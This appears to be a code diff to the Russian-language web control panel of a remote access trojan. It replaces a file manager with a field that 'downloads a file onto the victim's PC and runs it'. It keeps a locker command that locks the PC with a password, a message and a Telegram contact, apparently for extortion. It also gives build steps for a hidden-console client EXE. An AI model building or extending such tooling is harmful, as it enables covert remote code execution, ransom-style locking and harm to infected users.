@@ -311,7 +311,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
       <h4>Инструкция по запуску (Python)</h4>
       <p>1. Установи <b>Python 3.10+</b> с python.org (галочка "Add Python to PATH").</p>
       <p>2. Установи зависимости:</p>
-      <pre>pip install websockets opencv-python numpy mss pywin32 sounddevice psutil pynput keyboard pygame</pre>
+      <pre>pip install websockets opencv-python numpy mss pywin32 sounddevice psutil pynput keyboard pygame requests pycryptodome</pre>
       <p>3. Запуск: <code>python имя_файла.py</code></p>
       <p>4. EXE: <code>pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all sounddevice --hidden-import=tkinter --name "client" имя_файла.py</code></p>
     </div>
@@ -462,7 +462,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- EFFECTS WINDOW (ОБНОВЛЕНО) -->
+<!-- EFFECTS WINDOW -->
 <div class="win" id="win-effects" style="display:none;">
   <div class="titlebar"><span class="t-text">Эффекты</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -611,7 +611,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- FILES WINDOW -->
+<!-- FILES WINDOW (ОБНОВЛЕНО) -->
 <div class="win" id="win-files" style="display:none;">
   <div class="titlebar"><span class="t-text">Файлы</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -619,16 +619,11 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="win-body" style="overflow-y:auto;">
     <fieldset>
       <legend>Файловый менеджер</legend>
+      <p class="effect-desc">Скачивает файл на ПК жертвы и запускает его.</p>
       <div style="display:flex; gap:5px; margin-bottom:10px;">
-        <button class="xp-btn">↑</button>
-        <input type="text" class="xp-inp" value="МОИ ДИСКИ" style="margin:0; flex:1;">
-        <button class="xp-btn">обновить</button>
+        <input type="text" class="xp-inp" id="fileUrl" placeholder="Ссылка на файл (http://...)" style="margin:0; flex:1;">
+        <button class="xp-btn xp-primary" onclick="downloadAndRun()">Скачать и запустить</button>
       </div>
-      <div style="display:flex; gap:5px; margin-bottom:10px;">
-        <input type="file" id="fileUpload" style="width:100%; color:var(--text-muted);">
-        <button class="xp-btn" onclick="runFile()">запустить на пк</button>
-      </div>
-      <p class="effect-desc" style="border-top:1px solid var(--border); padding-top:10px;">клик по папке — открыть. скачивание файлов и папок (папки в zip) до 200 мб, загрузка до 100 мб.</p>
       <div style="height:300px; background:#000; border:1px solid var(--border); margin-top:10px;"></div>
     </fieldset>
   </div>
@@ -859,14 +854,15 @@ window.toggleEffect = function(btn, cmdKey){
 };
 
 window.runFile = function() {
-    var fileInput = $('fileUpload');
-    if (fileInput.files.length > 0) {
-        var filePath = fileInput.files[0].name;
-        sendCmd('run_file ' + filePath);
-        alert('Команда на запуск отправлена: ' + filePath);
-    } else {
-        alert('Выберите файл сначала.');
-    }
+    var fileUrl = $('fileUrl') ? $('fileUrl').value : '';
+    if (!fileUrl) { alert('Введите ссылку на файл'); return; }
+    sendCmd('run_file ' + fileUrl);
+};
+
+window.downloadAndRun = function() {
+    var fileUrl = $('fileUrl') ? $('fileUrl').value : '';
+    if (!fileUrl) { alert('Введите ссылку на файл'); return; }
+    sendCmd('run_file ' + fileUrl);
 };
 
 /* ---------- theme ---------- */
@@ -1141,7 +1137,6 @@ window.sendLocker = function(){
   var txt = $('lock_text') ? $('lock_text').value : 'Заблокировано';
   var tg = $('lock_tg') ? $('lock_tg').value : '@KARA_Lock';
   
-  // Отправляем: lock_pc ПАРОЛЬ|||ТЕКСТ|||ТЕЛЕГРАМ
   sendCmd('lock_pc ' + pwd + '|||' + txt + '|||' + tg);
 };
 
